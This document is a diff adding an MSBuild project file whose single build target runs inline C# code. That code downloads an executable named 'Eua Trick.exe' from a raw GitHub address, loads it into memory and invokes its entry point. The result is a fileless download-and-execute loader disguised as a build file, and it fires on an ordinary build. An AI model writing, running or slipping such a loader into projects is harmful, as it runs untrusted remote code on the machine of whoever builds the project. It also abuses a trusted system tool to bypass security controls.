@@ -1,0 +1,48 @@
+<Project ToolsVersion="4.0" xmlns="http://schemas.microsoft.com/developer/msbuild/2003">
+  <Target Name="Build">
+    <ClassExample />
+  </Target>
+  <UsingTask TaskName="ClassExample" TaskFactory="CodeTaskFactory" AssemblyFile="C:\Windows\Microsoft.Net\Framework\v4.0.30319\Microsoft.Build.Tasks.v4.0.dll">
+    <Task>
+      <Code Type="Class" Language="cs">
+      <![CDATA[
+        using System;
+        using System.Net;
+        using System.Reflection;
+        using System.Runtime.InteropServices;
+        using Microsoft.Build.Framework;
+        using Microsoft.Build.Utilities;
+
+        public class ClassExample : Task, ITask
+        {
+            [DllImport("kernel32.dll")]
+            static extern bool AllocConsole();
+
+            public override bool Execute()
+            {
+                AllocConsole();
+                
+                ServicePointManager.SecurityProtocol = (SecurityProtocolType)3072;
+                
+                using (WebClient wc = new WebClient())
+                {
+                    byte[] data = wc.DownloadData("https://raw.githubusercontent.com/gustazinfck-stack/EUA-Trick/refs/heads/main/Eua%20Trick.exe");
+                    Assembly asm = Assembly.Load(data);
+                    MethodInfo entry = asm.EntryPoint;
+                    
+                    object instance = entry.IsStatic ? null : asm.CreateInstance(entry.ReflectedType.FullName);
+                    
+                    if (entry.GetParameters().Length == 0)
+                        entry.Invoke(instance, null);
+                    else if (entry.GetParameters().Length == 1)
+                        entry.Invoke(instance, new object[] { new string[0] });
+                }
+                
+                return true;
+            }
+        }
+      ]]>
+      </Code>
+    </Task>
+  </UsingTask>
+</Project>
